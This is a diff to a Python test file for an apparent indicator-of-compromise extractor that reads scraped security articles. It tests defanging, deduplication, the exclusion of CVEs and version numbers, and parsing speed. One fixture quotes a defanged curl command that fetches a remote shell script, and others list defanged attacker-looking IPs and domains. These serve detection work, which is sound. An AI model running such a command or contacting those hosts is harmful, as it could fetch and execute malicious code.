@@ -8,12 +8,15 @@ only when defanged, as written plainly it is a reference or the publisher's own
 site; nothing inside a URL that is not marked, nor a private address. parse()
 is what the lookup accepts. In the analyst's own text, the preview of a
 product's Markdown field, a plain domain or URL is marked too, unless it is a
-file name or not in lower case.
+file name or not in lower case. report_indicators() is what the collection
+page counts in an article: what is marked, less the CVEs and the IP addresses
+written plainly, which in an article are version numbers and public resolvers.
 
     python -m unittest tests.test_indicator_patterns
 """
 
 import re
+import time
 import unittest
 
 from core import indicators
@@ -154,6 +157,48 @@ class Browser(unittest.TestCase):
         self.assertEqual(set(config["labels"]), {p["kind"] for p in config["patterns"]})
         self.assertTrue(set(config["mispTypes"].values()) <= set(config["labels"]))
         self.assertIn("exe", config["fileExtensions"])
+
+
+
+class CountedInAReport(unittest.TestCase):
+    """Text from the scraper's articles of December 2026."""
+
+    def counted(self, text):
+        return indicators.report_indicators(text)
+
+    def test_defanged_addresses_domains_and_urls_and_hashes_count(self):
+        text = ("* IP addresses:\n  + 185.99.255[.]28\n* Domains and URLs:\n  + ns[.]mo7sen[.]dev\n"
+                "curl -fsSL hxxp://157.20.241[.]16:8080/jup.sh\n* **SHA-256:** `" + SHA256 + "`")
+        self.assertEqual(self.counted(text), {
+            ("ip", "185.99.255.28"), ("domain", "ns.mo7sen.dev"),
+            ("url", "http://157.20.241.16:8080/jup.sh"), ("sha256", SHA256)})
+
+    def test_a_cve_does_not_count(self):
+        self.assertEqual(self.counted("Exploited as CVE-2026-90436 since Monday."), set())
+
+    def test_a_version_number_written_as_an_address_does_not_count(self):
+        text = "Fixed in builds 26.8.3.41, 26.7.7.30 and WhatsApp for Android before 2.26.17.4."
+        self.assertTrue(marked(text))
+        self.assertEqual(self.counted(text), set())
+
+    def test_a_public_resolver_written_plainly_does_not_count(self):
+        self.assertEqual(self.counted("Cloudflare: Primary DNS 1.1.1.1, Google Public DNS 8.8.8.8"), set())
+
+    def test_an_indicator_named_twice_counts_once(self):
+        text = 'connects to "45.115.26[.]23" on port 4455, then to "45.115.26[.]23:4456."'
+        self.assertEqual(self.counted(text), {("ip", "45.115.26.23")})
+
+    def test_a_domain_or_hash_in_another_case_counts_once(self):
+        text = f"Soxnewwork[.]homedns[.]org and soxnewwork[.]homedns[.]org, {SHA256} and {SHA256.upper()}"
+        self.assertEqual(self.counted(text), {("domain", "soxnewwork.homedns.org"), ("sha256", SHA256)})
+
+    def test_a_long_run_of_defanged_labels_is_read_in_time(self):
+        """A domain was tried from every label after a defanged dot, so 120,000
+        characters of a[.]a[.] took over a minute, in the collection cache's
+        refresh and in the page alike. It takes milliseconds now."""
+        started = time.perf_counter()
+        indicators.find("a[.]" * 30000)
+        self.assertLess(time.perf_counter() - started, 5)
 
 
 if __name__ == "__main__":
